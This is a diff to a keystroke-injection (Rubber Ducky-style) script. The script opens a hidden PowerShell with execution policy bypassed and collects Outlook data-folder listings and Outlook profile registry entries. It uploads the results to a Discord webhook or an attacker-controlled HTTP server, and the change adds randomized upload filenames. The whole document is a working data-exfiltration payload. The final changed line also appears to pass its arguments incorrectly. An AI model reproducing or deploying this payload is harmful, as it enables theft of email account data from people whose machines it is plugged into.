@@ -3,12 +3,13 @@ DELAY 1800
 GUI r
 DELAY 700
 STRING powershell -w hidden -nop -ep bypass -c
-STRING  "$sg=@{s='discord';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  "$sg=@{s='discord';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f,$nm){if(!(Test-Path
 STRING  $f)){return};if($sg.s -eq
 STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
-STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
-STRING tion:
-STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING 59-1');if(!$nm){$nm=[IO.Path]::GetFileName($f)};$nm=$nm+[guid]::NewGuid().ToString().Substring(
+STRING 0,4)+[IO.Path]::GetExtension($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposition
+STRING :
+STRING  form-data; name=`"files[0]`"; filename=`"$nm`"`r`nContent-Type:
 STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
@@ -17,5 +18,5 @@ STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TE
 STRING Item
 STRING  "$env:LOCALAPPDATA\Microsoft\Outlook" -EA 0|Select Name,Length,LastWriteTime|Out-File $o
 STRING  -Encoding utf8;Get-ItemProperty 'HKCU:\Software\Microsoft\Office\*\Outlook\Profiles\*' -EA
-STRING  0|Select *|Out-File $o -Append -Encoding utf8;UD $o"
+STRING  0|Select *|Out-File $o -Append -Encoding utf8;UD ($o,'outlook-export')"
 ENTER
